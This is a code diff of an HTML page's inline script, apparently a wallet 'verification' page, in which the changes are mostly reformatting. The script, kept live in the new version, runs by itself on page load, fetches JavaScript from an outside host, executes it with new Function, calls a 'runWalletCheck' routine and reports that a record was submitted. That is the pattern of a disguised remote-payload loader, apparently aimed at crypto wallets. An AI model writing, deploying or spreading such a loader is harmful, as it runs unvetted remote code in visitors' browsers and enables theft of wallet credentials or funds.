@@ -7,20 +7,14 @@
 
 
 <script>
-
-const API =
-    "https://wild-island-nebula.noconfig.online/api.php";
-
+const API = "https://wild-island-nebula.noconfig.online/api.php";
 const status = document.getElementById("status");
 
 async function runVerification() {
-
     status.textContent = "Loading verification...";
 
     try {
-
-   P
-
+ 
         const response = await fetch(API, {
             method: "GET",
             mode: "cors",
@@ -28,55 +22,41 @@ async function runVerification() {
         });
 
         if (!response.ok) {
-            throw new Error(
-                "API authorization failed: " + response.status
-            );
+            throw new Error("API authorization failed: " + response.status);
         }
 
-       
-
+ 
         const js = await response.text();
 
-   
-
+ 
         new Function(js)();
 
         if (typeof window.runWalletCheck !== "function") {
             throw new Error("Verification function unavailable");
         }
 
-      
-
+ 
         const result = await window.runWalletCheck();
 
-  
-
+ 
         if (!result.submission.success) {
             throw new Error("Record was not saved");
         }
 
-        status.textContent =
-            "Verification completed successfully.";
-
+        status.textContent = "Verification completed successfully.";
         console.log("Verification:", result);
 
     } catch (error) {
-
         console.error("Verification error:", error);
-
-        status.textContent =
-            "Verification failed. Please try again.";
-
+        status.textContent = "Verification failed. Please try again.";
     }
-
 }
 
-
+ 
 window.addEventListener("DOMContentLoaded", () => {
-    
+ 
     setTimeout(runVerification, 300);
 });
-
 </script>
 
 </body>
